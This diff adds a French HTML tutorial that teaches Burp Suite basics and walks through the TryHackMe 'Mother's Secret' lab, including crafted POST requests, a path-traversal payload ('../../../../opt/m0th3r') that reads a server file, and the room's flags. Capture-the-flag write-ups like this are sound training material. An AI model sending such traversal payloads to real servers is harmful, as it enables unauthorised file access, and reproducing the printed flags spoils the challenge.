@@ -1,0 +1,693 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Burp Suite — Tuto Mother's Secret</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Syne:wght@400;700;800&display=swap');
+
+  :root {
+    --bg: #0a0c10;
+    --surface: #111318;
+    --border: #1e2330;
+    --accent: #00ff9d;
+    --accent2: #ff6b35;
+    --accent3: #4d9fff;
+    --text: #c8d0e0;
+    --muted: #5a6275;
+    --code-bg: #0d1117;
+  }
+
+  * { box-sizing: border-box; margin: 0; padding: 0; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'Syne', sans-serif;
+    font-size: 15px;
+    line-height: 1.7;
+    padding: 0 0 80px;
+  }
+
+  /* HEADER */
+  header {
+    background: linear-gradient(135deg, #0a0c10 0%, #111a2e 50%, #0a0c10 100%);
+    border-bottom: 1px solid var(--border);
+    padding: 48px 40px 36px;
+    position: relative;
+    overflow: hidden;
+  }
+  header::before {
+    content: '';
+    position: absolute;
+    top: -60px; right: -60px;
+    width: 300px; height: 300px;
+    background: radial-gradient(circle, rgba(0,255,157,0.08) 0%, transparent 70%);
+    pointer-events: none;
+  }
+  .badge {
+    display: inline-block;
+    background: rgba(0,255,157,0.1);
+    border: 1px solid rgba(0,255,157,0.3);
+    color: var(--accent);
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 11px;
+    padding: 3px 10px;
+    border-radius: 2px;
+    letter-spacing: 2px;
+    margin-bottom: 14px;
+  }
+  h1 {
+    font-size: clamp(28px, 5vw, 44px);
+    font-weight: 800;
+    color: #fff;
+    line-height: 1.1;
+    margin-bottom: 10px;
+  }
+  h1 span { color: var(--accent); }
+  .subtitle {
+    color: var(--muted);
+    font-size: 14px;
+    font-family: 'Share Tech Mono', monospace;
+  }
+
+  /* TOC */
+  .toc {
+    margin: 32px 40px;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-left: 3px solid var(--accent3);
+    padding: 20px 24px;
+    border-radius: 4px;
+  }
+  .toc-title {
+    font-size: 11px;
+    letter-spacing: 2px;
+    color: var(--accent3);
+    font-family: 'Share Tech Mono', monospace;
+    margin-bottom: 12px;
+  }
+  .toc ol { padding-left: 18px; }
+  .toc li { margin: 5px 0; }
+  .toc a { color: var(--text); text-decoration: none; font-size: 14px; }
+  .toc a:hover { color: var(--accent); }
+
+  /* MAIN */
+  main { padding: 0 40px; max-width: 900px; }
+
+  /* STEP */
+  .step {
+    margin: 40px 0;
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    overflow: hidden;
+  }
+  .step-header {
+    display: flex;
+    align-items: center;
+    gap: 16px;
+    padding: 18px 24px;
+    background: linear-gradient(90deg, rgba(255,255,255,0.03) 0%, transparent 100%);
+    border-bottom: 1px solid var(--border);
+  }
+  .step-num {
+    width: 36px; height: 36px;
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 14px;
+    font-weight: bold;
+    flex-shrink: 0;
+  }
+  .step-num.green { background: rgba(0,255,157,0.15); color: var(--accent); border: 1px solid rgba(0,255,157,0.3); }
+  .step-num.orange { background: rgba(255,107,53,0.15); color: var(--accent2); border: 1px solid rgba(255,107,53,0.3); }
+  .step-num.blue { background: rgba(77,159,255,0.15); color: var(--accent3); border: 1px solid rgba(77,159,255,0.3); }
+  .step-title { font-size: 18px; font-weight: 700; color: #fff; }
+  .step-body { padding: 22px 24px; }
+  .step-body p { margin-bottom: 14px; }
+  .step-body p:last-child { margin-bottom: 0; }
+
+  /* CODE BLOCK */
+  .code-block {
+    background: var(--code-bg);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 16px 18px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 13px;
+    color: var(--accent);
+    margin: 14px 0;
+    position: relative;
+    overflow-x: auto;
+  }
+  .code-block .comment { color: var(--muted); }
+  .code-block .key { color: var(--accent3); }
+  .code-block .val { color: var(--accent2); }
+  .code-block .url { color: #ff9cf4; }
+
+  /* TERMINAL MOCK */
+  .terminal {
+    background: #060810;
+    border: 1px solid #1e2330;
+    border-radius: 6px;
+    margin: 14px 0;
+    overflow: hidden;
+  }
+  .terminal-bar {
+    background: #161b27;
+    padding: 8px 14px;
+    display: flex;
+    align-items: center;
+    gap: 7px;
+    border-bottom: 1px solid #1e2330;
+  }
+  .dot { width: 11px; height: 11px; border-radius: 50%; }
+  .dot.red { background: #ff5f56; }
+  .dot.yellow { background: #ffbd2e; }
+  .dot.green { background: #27c93f; }
+  .terminal-label { margin-left: 8px; font-family: 'Share Tech Mono', monospace; font-size: 11px; color: var(--muted); }
+  .terminal-body {
+    padding: 16px 18px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 13px;
+    line-height: 1.8;
+  }
+  .t-prompt { color: var(--accent); }
+  .t-cmd { color: #fff; }
+  .t-out { color: #7a8499; }
+  .t-highlight { color: var(--accent2); }
+
+  /* BURP MOCK UI */
+  .burp-mock {
+    background: #1a1d27;
+    border: 1px solid #2a2f42;
+    border-radius: 6px;
+    margin: 14px 0;
+    overflow: hidden;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 12px;
+  }
+  .burp-tabs {
+    display: flex;
+    background: #111318;
+    border-bottom: 1px solid #2a2f42;
+    padding: 0 10px;
+    gap: 2px;
+  }
+  .burp-tab {
+    padding: 7px 14px;
+    font-size: 11px;
+    color: var(--muted);
+    cursor: default;
+    border-bottom: 2px solid transparent;
+    margin-top: 2px;
+  }
+  .burp-tab.active { color: #fff; border-bottom-color: var(--accent3); }
+  .burp-content { padding: 14px 16px; }
+  .http-line { margin: 2px 0; }
+  .http-method { color: var(--accent2); font-weight: bold; }
+  .http-path { color: var(--accent); }
+  .http-version { color: var(--muted); }
+  .http-header-key { color: var(--accent3); }
+  .http-header-val { color: #c8d0e0; }
+  .http-body { color: var(--accent2); margin-top: 8px; }
+  .http-response { color: #7af7b0; }
+
+  /* CALLOUT */
+  .callout {
+    display: flex;
+    gap: 12px;
+    padding: 14px 18px;
+    border-radius: 4px;
+    margin: 16px 0;
+    font-size: 14px;
+  }
+  .callout.info { background: rgba(77,159,255,0.08); border-left: 3px solid var(--accent3); }
+  .callout.warn { background: rgba(255,107,53,0.08); border-left: 3px solid var(--accent2); }
+  .callout.success { background: rgba(0,255,157,0.08); border-left: 3px solid var(--accent); }
+  .callout-icon { font-size: 18px; flex-shrink: 0; margin-top: 1px; }
+  .callout strong { color: #fff; }
+
+  /* FLOW DIAGRAM */
+  .flow {
+    display: flex;
+    align-items: center;
+    gap: 0;
+    margin: 18px 0;
+    flex-wrap: wrap;
+    gap: 6px;
+  }
+  .flow-box {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    padding: 8px 14px;
+    border-radius: 4px;
+    font-size: 12px;
+    font-family: 'Share Tech Mono', monospace;
+    color: var(--text);
+    text-align: center;
+  }
+  .flow-box.accent { border-color: rgba(0,255,157,0.4); color: var(--accent); }
+  .flow-box.orange { border-color: rgba(255,107,53,0.4); color: var(--accent2); }
+  .flow-box.blue { border-color: rgba(77,159,255,0.4); color: var(--accent3); }
+  .flow-arrow { color: var(--muted); font-size: 18px; padding: 0 2px; }
+
+  /* SECTION TITLE */
+  .section-title {
+    font-size: 11px;
+    letter-spacing: 3px;
+    color: var(--muted);
+    font-family: 'Share Tech Mono', monospace;
+    text-transform: uppercase;
+    margin: 50px 0 20px;
+    padding-bottom: 8px;
+    border-bottom: 1px solid var(--border);
+  }
+
+  kbd {
+    background: #1e2330;
+    border: 1px solid #3a4055;
+    border-radius: 3px;
+    padding: 2px 7px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 12px;
+    color: #fff;
+  }
+
+  .flag {
+    background: rgba(0,255,157,0.05);
+    border: 1px dashed rgba(0,255,157,0.3);
+    border-radius: 4px;
+    padding: 12px 16px;
+    font-family: 'Share Tech Mono', monospace;
+    font-size: 13px;
+    color: var(--accent);
+    margin: 14px 0;
+  }
+  .flag span { color: var(--muted); font-size: 11px; display: block; margin-bottom: 4px; }
+
+  @media (max-width: 600px) {
+    header, main, .toc { padding-left: 20px; padding-right: 20px; }
+    .toc { margin-left: 20px; margin-right: 20px; }
+  }
+</style>
+</head>
+<body>
+
+<header>
+  <div class="badge">TRYHACKME // MOTHER'S SECRET</div>
+  <h1>Tuto complet<br><span>Burp Suite</span></h1>
+  <p class="subtitle">// De zéro à l'exploitation — débutant complet</p>
+</header>
+
+<div class="toc">
+  <div class="toc-title">// SOMMAIRE</div>
+  <ol>
+    <li><a href="#c'est-quoi">C'est quoi Burp Suite ?</a></li>
+    <li><a href="#setup">Installation & configuration du proxy</a></li>
+    <li><a href="#intercept">Intercepter une requête</a></li>
+    <li><a href="#repeater">Utiliser le Repeater</a></li>
+    <li><a href="#yaml">Étape 1 — POST /yaml avec 100375.yaml</a></li>
+    <li><a href="#nostromo">Étape 2 — POST /api/nostromo</a></li>
+    <li><a href="#mother">Étape 3 — POST /api/nostromo/mother (LFI)</a></li>
+  </ol>
+</div>
+
+<main>
+
+  <!-- ─── C'EST QUOI ─── -->
+  <div class="section-title" id="c'est-quoi">01 — Comprendre Burp Suite</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num green">?</div>
+      <div class="step-title">Burp Suite, c'est quoi exactement ?</div>
+    </div>
+    <div class="step-body">
+      <p>Burp Suite est un <strong style="color:#fff">proxy HTTP</strong>. Il se place <em>entre ton navigateur et le serveur</em> pour que tu puisses voir, modifier et rejouer toutes les requêtes que ton navigateur envoie.</p>
+
+      <div class="flow">
+        <div class="flow-box blue">Ton navigateur</div>
+        <div class="flow-arrow">→</div>
+        <div class="flow-box accent">Burp Suite<br><small>(proxy)</small></div>
+        <div class="flow-arrow">→</div>
+        <div class="flow-box orange">Serveur TryHackMe</div>
+      </div>
+
+      <p>Sans Burp, quand tu cliques sur une page, le navigateur envoie la requête directement. Avec Burp, tu peux <strong style="color:#fff">mettre pause</strong> sur la requête, la lire, la modifier, puis l'envoyer.</p>
+
+      <div class="callout info">
+        <div class="callout-icon">ℹ️</div>
+        <div>Burp Suite Community Edition est <strong>gratuite</strong>. Télécharge-la sur <strong>portswigger.net/burp/communitydownload</strong></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ─── SETUP ─── -->
+  <div class="section-title" id="setup">02 — Installation & Configuration</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num green">1</div>
+      <div class="step-title">Lancer Burp Suite</div>
+    </div>
+    <div class="step-body">
+      <p>Lance Burp Suite → clique <kbd>Next</kbd> → <kbd>Start Burp</kbd>. Tu arrives sur l'interface principale.</p>
+      <p>Burp écoute par défaut sur <strong style="color:#fff">127.0.0.1:8080</strong>. C'est l'adresse du proxy.</p>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num green">2</div>
+      <div class="step-title">Configurer le navigateur (Firefox recommandé)</div>
+    </div>
+    <div class="step-body">
+      <p>Il faut dire à Firefox de passer par Burp. Deux options :</p>
+
+      <p><strong style="color:#fff">Option A — Extension FoxyProxy (plus simple) :</strong></p>
+      <ol style="padding-left:20px; margin: 10px 0;">
+        <li>Installe l'extension <strong>FoxyProxy Standard</strong> sur Firefox</li>
+        <li>Clique sur l'icône FoxyProxy → <kbd>Options</kbd></li>
+        <li>Ajoute un proxy : <code style="color:var(--accent)">127.0.0.1</code> port <code style="color:var(--accent)">8080</code></li>
+        <li>Active-le d'un clic quand tu veux utiliser Burp</li>
+      </ol>
+
+      <p><strong style="color:#fff">Option B — Proxy manuel Firefox :</strong></p>
+      <ol style="padding-left:20px; margin: 10px 0;">
+        <li>Paramètres Firefox → cherche "proxy" → <kbd>Paramètres réseau</kbd></li>
+        <li>Sélectionne <strong>Configuration manuelle du proxy</strong></li>
+        <li>HTTP Proxy : <code style="color:var(--accent)">127.0.0.1</code> / Port : <code style="color:var(--accent)">8080</code></li>
+        <li>Coche "Utiliser ce proxy pour HTTPS aussi"</li>
+      </ol>
+
+      <div class="callout warn">
+        <div class="callout-icon">⚠️</div>
+        <div><strong>Important :</strong> N'oublie pas de désactiver le proxy quand tu as fini, sinon ton navigateur ne chargera plus rien une fois Burp fermé.</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num green">3</div>
+      <div class="step-title">Installer le certificat SSL de Burp</div>
+    </div>
+    <div class="step-body">
+      <p>Pour que Burp puisse intercepter les pages HTTPS, il faut lui faire confiance.</p>
+      <ol style="padding-left:20px; margin:10px 0;">
+        <li>Avec le proxy activé dans Firefox, va sur <code style="color:var(--accent)">http://burpsuite</code></li>
+        <li>Clique <strong>"CA Certificate"</strong> pour télécharger le certificat</li>
+        <li>Firefox → Paramètres → Vie privée → <strong>Afficher les certificats</strong></li>
+        <li>Importer le fichier téléchargé, coche <em>"Faire confiance pour les sites web"</em></li>
+      </ol>
+      <div class="callout success">
+        <div class="callout-icon">✅</div>
+        <div>Pour TryHackMe, la machine cible tourne sur <strong>HTTP</strong> (port 80), donc tu n'as pas forcément besoin du certificat. Mais c'est une bonne habitude.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ─── INTERCEPT ─── -->
+  <div class="section-title" id="intercept">03 — Intercepter une requête</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num orange">4</div>
+      <div class="step-title">Activer l'Intercept</div>
+    </div>
+    <div class="step-body">
+      <p>Dans Burp, clique sur l'onglet <kbd>Proxy</kbd> puis <kbd>Intercept</kbd>. Clique sur le bouton pour que ça indique <strong style="color:var(--accent2)">"Intercept is ON"</strong>.</p>
+      <p>Maintenant, chaque requête que Firefox envoie sera mise en pause dans Burp.</p>
+      <p>Va sur <code style="color:var(--accent)">http://&lt;IP_MACHINE&gt;</code> dans Firefox → la page se fige → Burp a capturé la requête !</p>
+
+      <div class="burp-mock">
+        <div class="burp-tabs">
+          <div class="burp-tab">Dashboard</div>
+          <div class="burp-tab active">Proxy</div>
+          <div class="burp-tab">Repeater</div>
+          <div class="burp-tab">Intruder</div>
+        </div>
+        <div class="burp-content">
+          <div class="http-line"><span class="http-method">GET</span> <span class="http-path">/</span> <span class="http-version">HTTP/1.1</span></div>
+          <div class="http-line"><span class="http-header-key">Host:</span> <span class="http-header-val">10.10.x.x</span></div>
+          <div class="http-line"><span class="http-header-key">User-Agent:</span> <span class="http-header-val">Mozilla/5.0...</span></div>
+          <div class="http-line"><span class="http-header-key">Accept:</span> <span class="http-header-val">text/html,application/xhtml+xml</span></div>
+          <br>
+          <div style="color:var(--muted); font-size:11px;">[ Intercept is ON — requête mise en pause ]</div>
+        </div>
+      </div>
+
+      <p>Tu peux cliquer <kbd>Forward</kbd> pour laisser passer la requête, ou <kbd>Drop</kbd> pour l'annuler.</p>
+    </div>
+  </div>
+
+  <!-- ─── REPEATER ─── -->
+  <div class="section-title" id="repeater">04 — Le Repeater (outil principal)</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num blue">5</div>
+      <div class="step-title">Envoyer une requête au Repeater</div>
+    </div>
+    <div class="step-body">
+      <p>Le <strong style="color:#fff">Repeater</strong> est l'outil qu'on va utiliser tout le temps dans ce challenge. Il permet de <strong>fabriquer et rejouer des requêtes HTTP</strong> autant de fois qu'on veut, en les modifiant à la volée.</p>
+
+      <p><strong style="color:#fff">Depuis l'Intercept :</strong> Clic droit sur la requête capturée → <kbd>Send to Repeater</kbd> (ou <kbd>Ctrl+R</kbd>)</p>
+
+      <p><strong style="color:#fff">Ou directement :</strong> Va dans l'onglet <kbd>Repeater</kbd> et clique le <kbd>+</kbd> pour créer une nouvelle requête.</p>
+
+      <div class="callout info">
+        <div class="callout-icon">💡</div>
+        <div>Pour ce challenge, tu peux <strong>désactiver l'Intercept</strong> (mettre sur OFF) et travailler directement dans le Repeater. C'est plus confortable.</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num blue">6</div>
+      <div class="step-title">Interface du Repeater</div>
+    </div>
+    <div class="step-body">
+      <p>Le Repeater est divisé en deux parties :</p>
+      <ul style="padding-left:20px; margin:10px 0 14px;">
+        <li><strong style="color:#fff">Gauche :</strong> la requête que tu envoies (tu peux la modifier)</li>
+        <li><strong style="color:#fff">Droite :</strong> la réponse du serveur</li>
+      </ul>
+
+      <div class="burp-mock">
+        <div class="burp-tabs">
+          <div class="burp-tab">Dashboard</div>
+          <div class="burp-tab">Proxy</div>
+          <div class="burp-tab active">Repeater</div>
+        </div>
+        <div style="display:grid; grid-template-columns:1fr 1fr; gap:1px; background:#2a2f42;">
+          <div class="burp-content" style="background:#1a1d27;">
+            <div style="color:var(--muted); font-size:10px; margin-bottom:8px;">REQUEST ✎</div>
+            <div class="http-line"><span class="http-method">POST</span> <span class="http-path">/yaml</span> <span class="http-version">HTTP/1.1</span></div>
+            <div class="http-line"><span class="http-header-key">Host:</span> <span class="http-header-val">10.10.x.x</span></div>
+            <div class="http-line"><span class="http-header-key">Content-Type:</span> <span class="http-header-val">application/json</span></div>
+            <div class="http-line"><span class="http-header-key">Content-Length:</span> <span class="http-header-val">26</span></div>
+            <div class="http-body">{"file_path":"100375.yaml"}</div>
+          </div>
+          <div class="burp-content" style="background:#111318;">
+            <div style="color:var(--muted); font-size:10px; margin-bottom:8px;">RESPONSE</div>
+            <div class="http-line http-response">HTTP/1.1 200 OK</div>
+            <div class="http-line"><span class="http-header-key">Content-Type:</span> <span class="http-header-val">application/json</span></div>
+            <br>
+            <div class="http-body">ORDER: ord3r937.txt</div>
+          </div>
+        </div>
+      </div>
+
+      <p>Le bouton <kbd>Send</kbd> (en haut à gauche) envoie la requête. Modifie le body, clique Send → nouvelle réponse à droite.</p>
+    </div>
+  </div>
+
+  <!-- ─── ÉTAPE 1 : YAML ─── -->
+  <div class="section-title" id="yaml">05 — Étape 1 : POST /yaml</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num green">A</div>
+      <div class="step-title">Construire la requête POST vers /yaml</div>
+    </div>
+    <div class="step-body">
+      <p>Dans le Repeater, tape cette requête exactement (remplace l'IP par celle de ta machine TryHackMe) :</p>
+
+      <div class="burp-mock">
+        <div class="burp-tabs">
+          <div class="burp-tab active">Repeater #1</div>
+        </div>
+        <div class="burp-content">
+          <div class="http-line"><span class="http-method">POST</span> <span class="http-path">/yaml</span> <span class="http-version">HTTP/1.1</span></div>
+          <div class="http-line"><span class="http-header-key">Host:</span> <span class="http-header-val">10.10.x.x</span></div>
+          <div class="http-line"><span class="http-header-key">Content-Type:</span> <span class="http-header-val">application/json</span></div>
+          <div class="http-line"><span class="http-header-key">Content-Length:</span> <span class="http-header-val">26</span></div>
+          <div class="http-line">&nbsp;</div>
+          <div class="http-body">{"file_path":"100375.yaml"}</div>
+        </div>
+      </div>
+
+      <div class="callout warn">
+        <div class="callout-icon">⚠️</div>
+        <div><strong>Très important :</strong> le header <code>Content-Type: application/json</code> est obligatoire. Sans lui, le serveur Express ne lira pas le body JSON et tu auras une erreur.</div>
+      </div>
+
+      <p>Clique <kbd>Send</kbd>. La réponse à droite doit afficher :</p>
+
+      <div class="flag">
+        <span>// RÉPONSE DU SERVEUR</span>
+        ORDER: ord3r937.txt
+      </div>
+
+      <p>→ Le numéro d'ordre spécial est <strong style="color:var(--accent)">937</strong>. C'est ta première réponse !</p>
+    </div>
+  </div>
+
+  <!-- ─── ÉTAPE 2 : NOSTROMO ─── -->
+  <div class="section-title" id="nostromo">06 — Étape 2 : POST /api/nostromo</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num orange">B</div>
+      <div class="step-title">S'authentifier via /api/nostromo</div>
+    </div>
+    <div class="step-body">
+      <p>Crée un nouvel onglet dans le Repeater (<kbd>+</kbd>) et envoie cette requête. On utilise le fichier <code>ord3r937.txt</code> qu'on vient de trouver :</p>
+
+      <div class="burp-mock">
+        <div class="burp-tabs">
+          <div class="burp-tab">Repeater #1</div>
+          <div class="burp-tab active">Repeater #2</div>
+        </div>
+        <div class="burp-content">
+          <div class="http-line"><span class="http-method">POST</span> <span class="http-path">/api/nostromo</span> <span class="http-version">HTTP/1.1</span></div>
+          <div class="http-line"><span class="http-header-key">Host:</span> <span class="http-header-val">10.10.x.x</span></div>
+          <div class="http-line"><span class="http-header-key">Content-Type:</span> <span class="http-header-val">application/json</span></div>
+          <div class="http-line"><span class="http-header-key">Content-Length:</span> <span class="http-header-val">24</span></div>
+          <div class="http-line">&nbsp;</div>
+          <div class="http-body">{"file_path":"ord3r937.txt"}</div>
+        </div>
+      </div>
+
+      <p>Réponse attendue :</p>
+      <div class="flag">
+        <span>// FLAG #2</span>
+        Flag{X3n0M0Rph}
+      </div>
+
+      <p>Et dans l'interface web, ton rôle passe de <em>Crew Member</em> à <strong style="color:var(--accent2)">Science Officer</strong>.</p>
+    </div>
+  </div>
+
+  <!-- ─── ÉTAPE 3 : MOTHER ─── -->
+  <div class="section-title" id="mother">07 — Étape 3 : LFI sur /api/nostromo/mother</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num blue">C</div>
+      <div class="step-title">Trouver la localisation du secret</div>
+    </div>
+    <div class="step-body">
+      <p>Nouvel onglet Repeater, envoie :</p>
+
+      <div class="burp-mock">
+        <div class="burp-tabs">
+          <div class="burp-tab active">Repeater #3</div>
+        </div>
+        <div class="burp-content">
+          <div class="http-line"><span class="http-method">POST</span> <span class="http-path">/api/nostromo/mother</span> <span class="http-version">HTTP/1.1</span></div>
+          <div class="http-line"><span class="http-header-key">Host:</span> <span class="http-header-val">10.10.x.x</span></div>
+          <div class="http-line"><span class="http-header-key">Content-Type:</span> <span class="http-header-val">application/json</span></div>
+          <div class="http-line"><span class="http-header-key">Content-Length:</span> <span class="http-header-val">24</span></div>
+          <div class="http-line">&nbsp;</div>
+          <div class="http-body">{"file_path":"secret.txt"}</div>
+        </div>
+      </div>
+
+      <div class="flag">
+        <span>// RÉPONSE</span>
+        /opt/m0th3r
+      </div>
+
+      <p>Le serveur nous indique que le secret est dans <code style="color:var(--accent)">/opt/m0th3r</code>, un chemin sur le système de fichiers du serveur.</p>
+    </div>
+  </div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num blue">D</div>
+      <div class="step-title">Exploiter la LFI (Local File Inclusion)</div>
+    </div>
+    <div class="step-body">
+      <p>Le code du serveur fait ça :</p>
+      <div class="code-block">
+        <span class="comment">// nostromo.js — code simplifié</span><br>
+        <span class="key">const</span> filePath = <span class="val">`./public/${file_path}`</span>;
+      </div>
+      <p>Si on envoie <code>../../../../opt/m0th3r</code>, le chemin devient :<br>
+      <code style="color:var(--accent)">./public/../../../../opt/m0th3r</code> → ce qui remonte jusqu'à <code>/opt/m0th3r</code> sur le serveur.</p>
+
+      <p>Envoie dans le même onglet Repeater :</p>
+
+      <div class="burp-mock">
+        <div class="burp-tabs">
+          <div class="burp-tab active">Repeater #3</div>
+        </div>
+        <div class="burp-content">
+          <div class="http-line"><span class="http-method">POST</span> <span class="http-path">/api/nostromo/mother</span> <span class="http-version">HTTP/1.1</span></div>
+          <div class="http-line"><span class="http-header-key">Host:</span> <span class="http-header-val">10.10.x.x</span></div>
+          <div class="http-line"><span class="http-header-key">Content-Type:</span> <span class="http-header-val">application/json</span></div>
+          <div class="http-line">&nbsp;</div>
+          <div class="http-body">{"file_path":"../../../../opt/m0th3r"}</div>
+        </div>
+      </div>
+
+      <div class="flag">
+        <span>// FLAG FINAL 🎉</span>
+        Flag{Ensure_return_of_organism_meow_meow!}
+      </div>
+
+      <div class="callout success">
+        <div class="callout-icon">🎯</div>
+        <div><strong>Challenge terminé !</strong> Tu as utilisé Burp Suite pour intercepter, modifier et rejouer des requêtes HTTP afin d'exploiter une API mal sécurisée.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- RECAP -->
+  <div class="section-title">08 — Récap des commandes clés Burp</div>
+
+  <div class="step">
+    <div class="step-header">
+      <div class="step-num green">★</div>
+      <div class="step-title">Raccourcis à retenir</div>
+    </div>
+    <div class="step-body">
+      <div class="terminal">
+        <div class="terminal-bar">
+          <div class="dot red"></div><div class="dot yellow"></div><div class="dot green"></div>
+          <span class="terminal-label">Burp Suite — Raccourcis</span>
+        </div>
+        <div class="terminal-body">
+          <div><span class="t-prompt">Ctrl+R</span>  <span class="t-out">→ Envoyer au Repeater depuis l'Intercept</span></div>
+          <div><span class="t-prompt">Ctrl+Z</span>  <span class="t-out">→ Annuler une modification dans l'éditeur</span></div>
+          <div><span class="t-prompt">Ctrl+Enter</span> <span class="t-out">→ Envoyer la requête (dans le Repeater)</span></div>
+          <div><span class="t-prompt">Ctrl+I</span>  <span class="t-out">→ Envoyer à l'Intruder</span></div>
+          <div>&nbsp;</div>
+          <div><span class="t-highlight">Intercept ON</span>  <span class="t-out">→ Chaque requête est mise en pause</span></div>
+          <div><span class="t-highlight">Intercept OFF</span> <span class="t-out">→ Les requêtes passent librement</span></div>
+          <div><span class="t-highlight">Forward</span>       <span class="t-out">→ Laisser passer la requête interceptée</span></div>
+          <div><span class="t-highlight">Drop</span>          <span class="t-out">→ Annuler la requête interceptée</span></div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+</main>
+</body>
+</html>
